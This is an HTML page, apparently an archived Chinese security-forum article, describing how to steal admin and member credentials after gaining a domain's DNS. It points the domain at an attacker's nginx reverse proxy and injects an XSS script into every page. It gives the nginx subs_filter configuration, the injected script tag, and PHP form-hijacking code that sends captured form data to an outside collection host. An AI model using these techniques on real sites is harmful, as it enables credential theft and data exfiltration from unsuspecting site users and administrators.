@@ -1,0 +1,224 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>利用反代获取管理员信息与脱裤</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>利用反代获取管理员信息与脱裤</h1>
+
+<div class="meta">
+
+作者：ziwen
+
+<br>
+
+发布时间：2016-12-29 13:20:38
+
+<br>
+
+浏览：9000
+
+&nbsp;&nbsp;
+
+评论：53
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">利用反代获取管理员信息与脱裤</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2016-12-29 13:20:38</span>
+<span class="meta_comments"><a href="articles-37501.html#comments">53</a></span>
+                        <span class="meta_author"><a href="members-profile-6946.html" title="ziwen" rel="author" class="article-meta-data"><i class="fa fa-user"></i>ziwen</a></span>
+                        <span class="meta_eyes">9000</span>
+                        <span class="meta_thumbs_up">3</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">思路来源于<a href="https://www.t00ls.com/thread-37421-1-1.html" target="_blank">https://www.t00ls.com/thread-37421-1-1.html</a><br>
+这个帖子里讨论的<br>
+<font color="Cyan">假如我们运气好社工到了域名密码<br>
+ 能否做一个类似CND加速代理的东西,把域名解析到我们自己的服务器，然后在我们自己服务器上监控数据截取后台地址及密码等敏感信息<br>
+</font><br>
+答案肯定是可以的，而且nginx反代是最方便的玩法，但仅仅获取管理密码，会不会太无聊了？<br>
+脱裤理论上也是可以的~<br>
+这样即使拿不到服务器权限，也可以危害到数据库。<br>
+<br>
+思路大概是这样：<br>
+获取到域名或dns权限-配置cname 或者a解析到自己的反代服务器-反代替换所有数据包加入xss代码-获取到登录表单<br>
+<br>
+<br>
+<font color="Red">0x01 nginx反代配置</font><br>
+<br>
+替换包内容可以用ngx_http_subs_filter_module来解决，效果都是差不多的。<br>
+<br>
+具体的安装过程和普通的三方模块一样<br>
+不会的可以参考：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.cnblogs.com%2Fdudu%2Fp%2Fnginx-subs_filter.html" target="_blank">http://www.cnblogs.com/dudu/p/nginx-subs_filter.html</a><br>
+安装过程不再赘述<br>
+<br>
+配置<br>
+新建一个站点的配置文件，<br>
+在/etc/nginx/nginx.config中配置subs_filter<br>
+如下内容<br>
+server<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;listen&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; 80;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;server_name&nbsp; &nbsp;&nbsp;&nbsp;<a href="https://www.t00ls.com/" target="_blank">www.反代服务器.com</a>;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;location / {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; proxy_pass&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;<a href="https://www.t00ls.com/" target="_blank">http://www.目标服务器.cn</a>;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; proxy_redirect&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; off;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; proxy_cache nuget-cache;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; proxy_cache_valid 168h;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; proxy_ignore_headers Set-Cookie Cache-Control;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; proxy_set_header&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;X-Real-IP&nbsp; &nbsp;&nbsp; &nbsp; $remote_addr;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; proxy_set_header&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;X-Forwarded-For $proxy_add_x_forwarded_for;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; subs_filter 11001072&nbsp; &nbsp; 123456789;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; index&nbsp; &nbsp;index.html index.htm index.php;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; }<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+这里的subs_filter&nbsp; &nbsp;11001072是网站上需要替换的代码，&nbsp;&nbsp;123456789是你想替换上去的内容<br>
+一般就替换&lt;/body&gt;到&lt;script src=http://xss.net/xss&gt;&lt;/script&gt;&lt;/body&gt;<br>
+重启nginx服务<br>
+<br>
+<br>
+systemctl restart nginx<br>
+<br>
+另外 配置文件里有一个 sub_filter_once on | off;<br>
+是控制替换次数的 on就会替换一次 off就全部替换&nbsp;&nbsp;看具体情况而定<br>
+<br>
+<font color="Red">0x02 xss代码配置</font><br>
+这里需要用到xss的表单劫持，一般用xss.js就够了。<br>
+百度到的xss平台一般都有这个模块，<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwebxss.net%2F" target="_blank">http://webxss.net/</a> 比如这个。。<br>
+<br>
+或者用一些第三方模块：<div id="code0"><pre><code> &lt;?php /**<br>
+ * @desc 转发文件<br>
+ * @team C0dePlay Team<br>
+ * @author Yaseng WwW.Yaseng.Me [<a href="/cdn-cgi/l/email-protection" class="__cf_email__" data-cfemail="ce97afbdaba0a98e9b8f9b8de0808b9a">[email&nbsp;protected]</a>]<br>
+ */ ini_set('display_errors', 'Off'); $id=$_GET['id']; if($_GET['y']){ $funcname=$_GET['funcname']; <br>
+$formname='"'.$_GET['formname'].'"'; $formid='"'.$_GET['formid'].'"'; echo "<br>
+ &nbsp; &nbsp; &nbsp; &nbsp; var&nbsp;&nbsp;xurl='http://xxx.sinaapp.com/xxxxx/xform.php?id={$id}';<br>
+ &nbsp; &nbsp; &nbsp; &nbsp; var form= ( $formname ) ?&nbsp;&nbsp;document.forms[$formname] :&nbsp;&nbsp;document.getElementById($formid);<br>
+<br>
+ &nbsp; &nbsp; &nbsp; &nbsp; "; if($funcname){ echo 'function getForm(e){var t,n="",r="",i,s;for(t=0;t&lt;e.length;t++){i=e[t];<br>
+if(i.name!=""){if(i.type=="select-one")s=i.options[i.selectedIndex].value;else if(i.type=="checkbox"<br>
+||i.type=="radio"){if(i.checked==0)continue;s=i.value}else{if(i.type=="button"||i.type=="submit"<br>
+||i.type=="reset"||i.type=="image")continue;s=i.value}s=encodeURIComponent(s),n+=r+i.name+"="+s,r="&amp;"}}return n} '."<br>
+&nbsp; &nbsp;&nbsp;&nbsp;$funcname=xss.proxy($funcname,function(){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;xss.ajax(xurl,getForm(form));<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;})" ;<br>
+<br>
+ &nbsp; &nbsp; &nbsp; &nbsp; }else{ echo 'xss.xform(form,xurl);';<br>
+<br>
+ &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+<br>
+ }else{ $url=$_SERVER['HTTP_REFERER']; $data=""; foreach($_REQUEST as $k=&gt;$v){ $data.="|$k=$v";<br>
+<br>
+&nbsp;&nbsp;}<br>
+<br>
+file_get_contents("http://xxx.sinaapp.com/index.php?do=api&amp;id={$id}&amp;data={$data}&amp;url={$url}");<br>
+<br>
+ } ?&gt;</code></pre></div>都可以实现。<br>
+<br>
+<font color="Red">0x03 最后</font><br>
+都配置ok之后，再打开目标站的就会自动被解析到我们的反代服务器，然后会员、管理员登录信息就都会被获取到xss平台，可以实现类似脱裤的效果。<br>
+<br>
+成功案例参考：<br>
+<br>
+</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/69/46_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-6946.html"><span>ziwen</span></a><span class="posts">篇文章</span><span class="posts">篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
